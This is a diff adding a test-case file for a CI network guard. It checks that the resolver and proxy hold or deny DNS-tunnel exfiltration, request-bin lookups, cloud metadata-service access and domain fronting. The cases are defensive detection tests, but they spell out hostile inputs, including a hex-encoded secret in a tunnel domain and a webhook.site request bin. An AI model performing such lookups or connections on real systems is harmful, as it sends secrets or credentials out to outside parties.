@@ -1,0 +1,35 @@
+# Names looked up through the CI job's resolver (client "proxy", doc 16
+# §10.2), and connections it checks against its answers.
+
+[[case]]
+name = "Resolver: data encoded into a DNS name (a TXT tunnel)"
+client = "proxy"
+tool = "ProxyResolve"
+args = { url = "https://6d79207365637265742069732068756e74657232aa.t.example/", type = "TXT" }
+detector = "clampd.net.dns_tunnel"
+expect = { laptop_dev = "hold", ci = "deny" }
+
+[[case]]
+name = "Resolver: looking up a request bin"
+client = "proxy"
+tool = "ProxyResolve"
+args = { url = "https://abc123.webhook.site/", type = "A" }
+detector = "clampd.net.exfil_service"
+expect = { laptop_dev = "hold", ci = "deny" }
+
+[[case]]
+name = "Resolver: looking up the cloud metadata service by name"
+client = "proxy"
+tool = "ProxyResolve"
+args = { url = "https://metadata.google.internal/", type = "A" }
+detector = "clampd.net.metadata"
+expect = { laptop_dev = "deny", ci = "deny" }
+
+[[case]]
+name = "Proxy: an allowed name at an IP the resolver never gave for it (domain fronting, curl --resolve)"
+client = "proxy"
+tool = "ProxyConnect"
+args = { url = "https://api.github.com:443/", ip_url = "https://192.0.2.66:443/" }
+text_fields = { "net.sni_mismatch" = "unresolved" }
+detector = "clampd.net.sni_mismatch"
+expect = { laptop_dev = "hold", ci = "deny" }
